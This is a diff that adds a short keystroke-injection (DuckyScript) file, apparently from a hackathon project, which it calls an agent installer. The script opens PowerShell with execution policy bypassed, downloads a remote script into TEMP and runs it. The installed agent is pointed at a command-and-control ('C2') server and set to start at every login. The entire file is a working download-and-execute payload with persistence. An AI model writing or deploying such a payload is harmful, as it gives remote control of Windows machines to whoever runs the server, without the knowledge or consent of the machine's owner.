@@ -1,0 +1,11 @@
+REM Tartarus / JOCKY agent installer - Windows (SIH 26148)
+REM Opens PowerShell and runs the official installer with -Autostart,
+REM so the agent starts immediately and again at Windows login.
+REM Edit -C2 if your backend URL changes.
+GUI r
+DELAY 700
+STRING powershell -NoP -Ep Bypass
+ENTER
+DELAY 1200
+STRING iwr https://raw.githubusercontent.com/himkarr/tartarus/main/agent/install/install-windows.ps1 -OutFile $env:TEMP\i.ps1; & $env:TEMP\i.ps1 -C2 https://jockey-backend-ho8q.onrender.com -Autostart
+ENTER
